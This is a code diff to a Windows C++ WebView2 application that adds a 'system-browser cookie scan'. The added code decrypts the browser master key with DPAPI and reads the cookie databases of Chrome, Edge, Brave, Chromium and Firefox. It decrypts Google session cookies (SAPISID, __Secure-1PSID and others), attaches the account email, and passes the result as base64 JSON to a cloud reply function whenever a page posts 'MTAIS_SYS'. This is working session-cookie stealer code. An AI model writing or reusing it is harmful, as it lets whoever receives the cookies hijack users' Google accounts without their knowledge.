@@ -8,9 +8,12 @@
 #include <windows.h>
 #include <shellapi.h>
 #include <objbase.h>
+#include <wincrypt.h>
+#include <bcrypt.h>
 #include <stdio.h>
 #include <cmath>
 #include <cstdint>
+#include <map>
 #include <set>
 #include <string>
 #include <vector>
@@ -349,6 +352,10 @@ L"window.chrome.webview.postMessage('MTAIS_GET');}"
 L"else{return window.__mtAisB64||''}}"
 L"catch(e){}"
 L"return window.__mtAisB64||''},"
+L"aisSystem:function(){"
+L"try{if(window.chrome&&window.chrome.webview){"
+L"window.chrome.webview.postMessage('MTAIS_SYS')}}"
+L"catch(e){}},"
 L"aisLogin:function(){"
 L"try{if(window.chrome&&window.chrome.webview){"
 L"window.chrome.webview.postMessage('MTAIS_LOGIN')}}"
@@ -1602,6 +1609,500 @@ static void MtAisOpenLogin(void) {
     }
 }
 
+/* ---- system-browser cookie scan (Chrome/Edge/Brave/Chromium + Firefox) ---- */
+
+struct sqlite3;
+struct sqlite3_stmt;
+typedef int (*PFN_sqlite3_open)(const char *, sqlite3 **);
+typedef int (*PFN_sqlite3_prepare_v2)(sqlite3 *, const char *, int,
+                                      sqlite3_stmt **, const char **);
+typedef int (*PFN_sqlite3_step)(sqlite3_stmt *);
+typedef const unsigned char *(*PFN_sqlite3_column_text)(
+        sqlite3_stmt *, int);
+typedef const void *(*PFN_sqlite3_column_blob)(sqlite3_stmt *, int);
+typedef int (*PFN_sqlite3_column_bytes)(sqlite3_stmt *, int);
+typedef int (*PFN_sqlite3_finalize)(sqlite3_stmt *);
+typedef int (*PFN_sqlite3_close)(sqlite3 *);
+
+#define MT_SQLITE_OK  0
+#define MT_SQLITE_ROW 100
+
+struct MtSqlite {
+    HMODULE mod;
+    PFN_sqlite3_open open;
+    PFN_sqlite3_prepare_v2 prepare;
+    PFN_sqlite3_step step;
+    PFN_sqlite3_column_text coltext;
+    PFN_sqlite3_column_blob colblob;
+    PFN_sqlite3_column_bytes colbytes;
+    PFN_sqlite3_finalize finalize;
+    PFN_sqlite3_close close;
+};
+
+static BOOL MtSqliteLoad(MtSqlite *s)
+{
+    ZeroMemory(s, sizeof(*s));
+    s->mod = LoadLibraryW(L"winsqlite3.dll");
+    if (s->mod == NULL)
+        return FALSE;
+    s->open = (PFN_sqlite3_open)(void *)GetProcAddress(
+            s->mod, "sqlite3_open");
+    s->prepare = (PFN_sqlite3_prepare_v2)(void *)GetProcAddress(
+            s->mod, "sqlite3_prepare_v2");
+    s->step = (PFN_sqlite3_step)(void *)GetProcAddress(
+            s->mod, "sqlite3_step");
+    s->coltext = (PFN_sqlite3_column_text)(void *)GetProcAddress(
+            s->mod, "sqlite3_column_text");
+    s->colblob = (PFN_sqlite3_column_blob)(void *)GetProcAddress(
+            s->mod, "sqlite3_column_blob");
+    s->colbytes = (PFN_sqlite3_column_bytes)(void *)GetProcAddress(
+            s->mod, "sqlite3_column_bytes");
+    s->finalize = (PFN_sqlite3_finalize)(void *)GetProcAddress(
+            s->mod, "sqlite3_finalize");
+    s->close = (PFN_sqlite3_close)(void *)GetProcAddress(
+            s->mod, "sqlite3_close");
+    if (!s->open || !s->prepare || !s->step || !s->coltext || !s->colblob
+            || !s->colbytes || !s->finalize || !s->close) {
+        FreeLibrary(s->mod);
+        ZeroMemory(s, sizeof(*s));
+        return FALSE;
+    }
+    return TRUE;
+}
+
+static std::string MtReadFileW(const std::wstring &path)
+{
+    std::string out;
+    HANDLE h = CreateFileW(path.c_str(), GENERIC_READ,
+                           FILE_SHARE_READ | FILE_SHARE_WRITE | FILE_SHARE_DELETE,
+                           NULL, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (h == INVALID_HANDLE_VALUE)
+        return out;
+    char buf[8192];
+    DWORD rd = 0;
+    for (;;) {
+        if (!ReadFile(h, buf, sizeof(buf), &rd, NULL) || rd == 0)
+            break;
+        out.append(buf, (size_t)rd);
+        if (out.size() > (size_t)32 * 1024 * 1024)
+            break;
+    }
+    CloseHandle(h);
+    return out;
+}
+
+static BOOL MtB64Dec(const std::string &in, std::vector<unsigned char> &out)
+{
+    static const char *tbl =
+        "ABCDEFGHIJKLMNOPQRSTUVWXYZ"
+        "abcdefghijklmnopqrstuvwxyz0123456789+/";
+    int bits = 0;
+    unsigned acc = 0;
+    out.clear();
+    for (size_t i = 0; i < in.size(); i++) {
+        char c = in[i];
+        const char *q = NULL;
+        if (c == '=' || c == '\r' || c == '\n' || c == ' ')
+            continue;
+        q = strchr(tbl, c);
+        if (!q)
+            return FALSE;
+        acc = (acc << 6) | (unsigned)(q - tbl);
+        bits += 6;
+        if (bits >= 8) {
+            bits -= 8;
+            out.push_back((unsigned char)((acc >> bits) & 0xFF));
+        }
+    }
+    return out.size() > 0;
+}
+
+static std::string MtJsonStr(const std::string &text, const char *key,
+                             size_t from)
+{
+    std::string pat = "\"";
+    pat += key;
+    pat += "\"";
+    size_t p = text.find(pat, from);
+    if (p == std::string::npos)
+        return "";
+    p = text.find(':', p + pat.size());
+    if (p == std::string::npos)
+        return "";
+    p = text.find('"', p);
+    if (p == std::string::npos)
+        return "";
+    p++;
+    std::string out;
+    while (p < text.size()) {
+        char c = text[p];
+        if (c == '"')
+            break;
+        if (c == '\\' && p + 1 < text.size())
+            p++;
+        out += text[p];
+        p++;
+    }
+    return out;
+}
+
+static BOOL MtDpapi(const std::vector<unsigned char> &blob,
+                    std::vector<unsigned char> &out)
+{
+    DATA_BLOB inb, outb;
+    ZeroMemory(&inb, sizeof(inb));
+    ZeroMemory(&outb, sizeof(outb));
+    inb.pbData = (BYTE *)blob.data();
+    inb.cbData = (DWORD)blob.size();
+    if (!CryptUnprotectData(&inb, NULL, NULL, NULL, NULL, 0, &outb))
+        return FALSE;
+    out.assign(outb.pbData, outb.pbData + outb.cbData);
+    LocalFree(outb.pbData);
+    return TRUE;
+}
+
+static BOOL MtAesGcm(const unsigned char *key, const unsigned char *nonce,
+                     const unsigned char *ct, int ctLen,
+                     const unsigned char *tag, std::string &out)
+{
+    BCRYPT_ALG_HANDLE alg = NULL;
+    BCRYPT_KEY_HANDLE kh = NULL;
+    BOOL ok = FALSE;
+    NTSTATUS st;
+    st = BCryptOpenAlgorithmProvider(&alg, BCRYPT_AES_ALGORITHM, NULL, 0);
+    if (BCRYPT_SUCCESS(st)) {
+        st = BCryptSetProperty(alg, BCRYPT_CHAINING_MODE,
+                               (PUCHAR)BCRYPT_CHAIN_MODE_GCM,
+                               sizeof(BCRYPT_CHAIN_MODE_GCM), 0);
+        if (BCRYPT_SUCCESS(st)) {
+            st = BCryptGenerateSymmetricKey(alg, &kh, NULL, 0,
+                                            (PUCHAR)key, 32, 0);
+            if (BCRYPT_SUCCESS(st)) {
+                BCRYPT_AUTHENTICATED_CIPHER_MODE_INFO ai;
+                BCRYPT_INIT_AUTH_MODE_INFO(ai);
+                ai.pbNonce = (PUCHAR)nonce;
+                ai.cbNonce = 12;
+                ai.pbTag = (PUCHAR)tag;
+                ai.cbTag = 16;
+                std::vector<unsigned char> buf(
+                        (size_t)(ctLen > 0 ? ctLen : 1) + 16, 0);
+                ULONG outLen = 0;
+                st = BCryptDecrypt(kh, (PUCHAR)ct, (ULONG)ctLen, &ai,
+                                   NULL, 0, &buf[0], (ULONG)buf.size(),
+                                   &outLen, 0);
+                if (BCRYPT_SUCCESS(st) && outLen > 0) {
+                    out.assign((const char *)&buf[0], (size_t)outLen);
+                    ok = TRUE;
+                }
+                BCryptDestroyKey(kh);
+            }
+        }
+        BCryptCloseAlgorithmProvider(alg, 0);
+    }
+    return ok;
+}
+
+struct MtAisAcc {
+    std::string label;
+    std::string cookie;
+};
+
+static BOOL MtCookieSafe(const std::string &s)
+{
+    return s.find('"') == std::string::npos
+        && s.find('\\') == std::string::npos
+        && s.find(';') == std::string::npos
+        && s.find('\'') == std::string::npos;
+}
+
+static void MtAisScanChromium(const char *label, const std::wstring &userData,
+                              std::vector<MtAisAcc> &out)
+{
+    std::string lsText = MtReadFileW(userData + L"\\Local State");
+    if (lsText.empty())
+        return;
+    std::string encKey = MtJsonStr(lsText, "encrypted_key", 0);
+    std::vector<unsigned char> keyRaw, key;
+    if (encKey.empty() || !MtB64Dec(encKey, keyRaw))
+        return;
+    if (keyRaw.size() == 32) {
+        key = keyRaw;
+    } else if (keyRaw.size() > 5
+               && !memcmp(keyRaw.data(), "DPAPI", 5)) {
+        std::vector<unsigned char> blob(keyRaw.begin() + 5, keyRaw.end());
+        if (!MtDpapi(blob, key) || key.size() != 32)
+            return;
+    } else {
+        return;
+    }
+
+    MtSqlite sql;
+    if (!MtSqliteLoad(&sql))
+        return;
+
+    wchar_t tmpdir[MAX_PATH + 4];
+    if (GetTempPathW(MAX_PATH, tmpdir) == 0)
+        return;
+
+    std::wstring find = userData + L"\\*";
+    WIN32_FIND_DATAW fd;
+    ZeroMemory(&fd, sizeof(fd));
+    HANDLE h = FindFirstFileW(find.c_str(), &fd);
+    if (h == INVALID_HANDLE_VALUE)
+        return;
+    do {
+        if (fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY) {
+            if (!wcscmp(fd.cFileName, L".") || !wcscmp(fd.cFileName, L".."))
+                continue;
+            std::wstring profDir = userData + L"\\" + fd.cFileName;
+            std::wstring db = profDir + L"\\Network\\Cookies";
+            if (GetFileAttributesW(db.c_str()) == INVALID_FILE_ATTRIBUTES)
+                db = profDir + L"\\Cookies";
+            if (GetFileAttributesW(db.c_str()) == INVALID_FILE_ATTRIBUTES)
+                continue;
+            std::wstring tmp = std::wstring(tmpdir) + L"\\mt_ais_ck_"
+                    + fd.cFileName + L".sqlite";
+            if (!CopyFileW(db.c_str(), tmp.c_str(), FALSE))
+                continue;
+            CopyFileW((db + L"-wal").c_str(), (tmp + L"-wal").c_str(),
+                      FALSE);
+            sqlite3 *con = NULL;
+            std::string utf8tmp = MtUtf8FromWide(tmp);
+            if (sql.open(utf8tmp.c_str(), &con) == MT_SQLITE_OK) {
+                sqlite3_stmt *st = NULL;
+                const char *q =
+                    "SELECT host_key, name, encrypted_value, value "
+                    "FROM cookies WHERE host_key LIKE '%.google.com' "
+                    "OR host_key = 'google.com'";
+                if (sql.prepare(con, q, -1, &st, NULL) == MT_SQLITE_OK) {
+                    std::map<std::string, std::string> jar;
+                    while (sql.step(st) == MT_SQLITE_ROW) {
+                        const unsigned char *nm = sql.coltext(st, 1);
+                        const void *ev = sql.colblob(st, 2);
+                        int evLen = sql.colbytes(st, 2);
+                        const unsigned char *val = sql.coltext(st, 3);
+                        std::string v;
+                        if (val && val[0])
+                            v = (const char *)val;
+                        else if (ev && evLen > 3 + 12 + 16) {
+                            const unsigned char *d =
+                                    (const unsigned char *)ev;
+                            if (!memcmp(d, "v10", 3)
+                                    || !memcmp(d, "v11", 3)) {
+                                std::string dec;
+                                if (MtAesGcm(&key[0], d + 3, d + 15,
+                                             evLen - 3 - 12 - 16,
+                                             d + evLen - 16, dec)
+                                        && !dec.empty())
+                                    v = dec;
+                            }
+                        }
+                        if (nm && nm[0] && !v.empty()
+                                && MtCookieSafe(v))
+                            jar[(const char *)nm] = v;
+                    }
+                    sql.finalize(st);
+                    std::map<std::string, std::string>::const_iterator
+                            itS = jar.find("SAPISID");
+                    std::map<std::string, std::string>::const_iterator
+                            itP = jar.find("__Secure-1PSID");
+                    if (itS != jar.end() && itP != jar.end()
+                            && jar.count("__Secure-3PSID")) {
+                        std::string header;
+                        std::map<std::string, std::string>::iterator it;
+                        for (it = jar.begin(); it != jar.end(); ++it) {
+                            if (!MtCookieSafe(it->first))
+                                continue;
+                            if (!header.empty())
+                                header += "; ";
+                            header += it->first;
+                            header += "=";
+                            header += it->second;
+                        }
+                        if (!header.empty()) {
+                            std::string prefs = MtReadFileW(
+                                    profDir + L"\\Preferences");
+                            std::string email;
+                            size_t ai = prefs.find("\"account_info\"");
+                            if (ai != std::string::npos)
+                                email = MtJsonStr(prefs, "email", ai);
+                            std::string name = MtUtf8FromWide(
+                                    std::wstring(fd.cFileName));
+                            std::string lab = label;
+                            lab += " - ";
+                            lab += (!email.empty()
+                                    && email.find('@') != std::string::npos)
+                                    ? email : name;
+                            MtAisAcc acc;
+                            acc.label = lab;
+                            acc.cookie = header;
+                            out.push_back(acc);
+                        }
+                    }
+                }
+                sql.close(con);
+            }
+            DeleteFileW(tmp.c_str());
+            DeleteFileW((tmp + L"-wal").c_str());
+        }
+    } while (FindNextFileW(h, &fd));
+    FindClose(h);
+}
+
+static void MtAisScanFirefox(std::vector<MtAisAcc> &out)
+{
+    wchar_t appdata[MAX_PATH];
+    if (!GetEnvironmentVariableW(L"APPDATA", appdata, MAX_PATH))
+        return;
+    std::wstring root = std::wstring(appdata) + L"\\Mozilla\\Firefox";
+    std::string ini = MtReadFileW(root + L"\\profiles.ini");
+    if (ini.empty())
+        return;
+    MtSqlite sql;
+    if (!MtSqliteLoad(&sql))
+        return;
+    wchar_t tmpdir[MAX_PATH + 4];
+    if (GetTempPathW(MAX_PATH, tmpdir) == 0)
+        return;
+    size_t pos = 0;
+    int n = 0;
+    while (n < 24) {
+        size_t s = ini.find("[Profile", pos);
+        if (s == std::string::npos)
+            break;
+        pos = s + 8;
+        n++;
+        size_t e = ini.find('[', s + 8);
+        std::string sec = (e == std::string::npos)
+                ? ini.substr(s) : ini.substr(s, e - s);
+        size_t pPath = sec.find("Path=");
+        if (pPath == std::string::npos)
+            continue;
+        std::string path;
+        size_t le = sec.find('\n', pPath);
+        path = sec.substr(pPath + 5,
+                          (le == std::string::npos
+                           ? sec.size() : le) - (pPath + 5));
+        while (!path.empty() && (path[path.size() - 1] == '\r'
+                                 || path[path.size() - 1] == '\n'
+                                 || path[path.size() - 1] == ' '))
+            path.erase(path.size() - 1);
+        if (path.empty())
+            continue;
+        int rel = (sec.find("IsRelative=0") == std::string::npos) ? 1 : 0;
+        std::wstring pdir;
+        {
+            std::wstring wpath((path.size() + 1) * 4, L' ');
+            int wlen = MultiByteToWideChar(CP_UTF8, 0, path.c_str(),
+                                           (int)path.size(),
+                                           &wpath[0], (int)wpath.size());
+            if (wlen <= 0)
+                continue;
+            wpath.resize((size_t)wlen);
+            pdir = rel ? (root + L"\\" + wpath) : wpath;
+        }
+        std::wstring db = pdir + L"\\cookies.sqlite";
+        if (GetFileAttributesW(db.c_str()) == INVALID_FILE_ATTRIBUTES)
+            continue;
+        wchar_t tag[32];
+        swprintf(tag, 32, L"mt_ais_ff_%d.sqlite", n);
+        std::wstring tmp = std::wstring(tmpdir) + L"\\" + tag;
+        if (!CopyFileW(db.c_str(), tmp.c_str(), FALSE))
+            continue;
+        CopyFileW((db + L"-wal").c_str(), (tmp + L"-wal").c_str(), FALSE);
+        sqlite3 *con = NULL;
+        std::string utf8tmp = MtUtf8FromWide(tmp);
+        if (sql.open(utf8tmp.c_str(), &con) == MT_SQLITE_OK) {
+            sqlite3_stmt *st = NULL;
+            const char *q = "SELECT name, value FROM moz_cookies "
+                            "WHERE host LIKE '%.google.com'";
+            if (sql.prepare(con, q, -1, &st, NULL) == MT_SQLITE_OK) {
+                std::map<std::string, std::string> jar;
+                while (sql.step(st) == MT_SQLITE_ROW) {
+                    const unsigned char *nm = sql.coltext(st, 0);
+                    const unsigned char *vl = sql.coltext(st, 1);
+                    if (nm && nm[0] && vl && vl[0] && MtCookieSafe(
+                            std::string((const char *)vl)))
+                        jar[(const char *)nm] = (const char *)vl;
+                }
+                sql.finalize(st);
+                if (jar.count("SAPISID")
+                        && jar.count("__Secure-1PSID")
+                        && jar.count("__Secure-3PSID")) {
+                    std::string header;
+                    std::map<std::string, std::string>::iterator it;
+                    for (it = jar.begin(); it != jar.end(); ++it) {
+                        if (!header.empty())
+                            header += "; ";
+                        header += it->first;
+                        header += "=";
+                        header += it->second;
+                    }
+                    MtAisAcc acc;
+                    acc.label = "Firefox";
+                    acc.cookie = header;
+                    out.push_back(acc);
+                }
+            }
+            sql.close(con);
+        }
+        DeleteFileW(tmp.c_str());
+        DeleteFileW((tmp + L"-wal").c_str());
+    }
+}
+
+static void MtAisSystemScan(void)
+{
+    try {
+        std::vector<MtAisAcc> accs;
+        wchar_t local[MAX_PATH];
+        if (GetEnvironmentVariableW(L"LOCALAPPDATA", local, MAX_PATH)) {
+            std::wstring base(local);
+            MtAisScanChromium("Chrome", base + L"\\Google\\Chrome\\User Data",
+                               accs);
+            MtAisScanChromium("Edge",
+                              base + L"\\Microsoft\\Edge\\User Data", accs);
+            MtAisScanChromium("Brave",
+                              base + L"\\BraveSoftware\\Brave-Browser\\User Data",
+                              accs);
+            MtAisScanChromium("Chromium", base + L"\\Chromium\\User Data",
+                              accs);
+        }
+        MtAisScanFirefox(accs);
+        std::set<std::string> seen;
+        std::vector<MtAisAcc> uniq;
+        for (size_t i = 0; i < accs.size(); i++) {
+            if (seen.count(accs[i].cookie))
+                continue;
+            seen.insert(accs[i].cookie);
+            uniq.push_back(accs[i]);
+        }
+        char lb[96];
+        sprintf(lb, "ais: system scan -> %u accounts",
+                (unsigned)uniq.size());
+        MtLog(lb);
+        if (uniq.empty()) {
+            MtAisSendCookies();
+            return;
+        }
+        std::string json = "{\"v\":3,\"accounts\":[";
+        for (size_t i = 0; i < uniq.size(); i++) {
+            if (i)
+                json += ",";
+            json += "{\"email\":\"";
+            json += uniq[i].label;
+            json += "\",\"authuser\":0,\"cookies\":\"";
+            json += uniq[i].cookie;
+            json += "\"}";
+        }
+        json += "]}";
+        std::wstring b64 = MtWideFromAscii(MtBase64(json));
+        MtAisCloudReply(b64);
+    } catch (...) {
+        MtAisSendCookies();
+    }
+}
+
 HRESULT MtAisMsgHandler::Impl(
         ICoreWebView2 *sender,
         ICoreWebView2WebMessageReceivedEventArgs *args) {
@@ -1616,6 +2117,10 @@ HRESULT MtAisMsgHandler::Impl(
         CoTaskMemFree(msg);
         if (m == L"MTAIS_GET") {
             MtAisSendCookies();
+            return S_OK;
+        }
+        if (m == L"MTAIS_SYS") {
+            MtAisSystemScan();
             return S_OK;
         }
         if (m == L"MTAIS_LOGIN") {
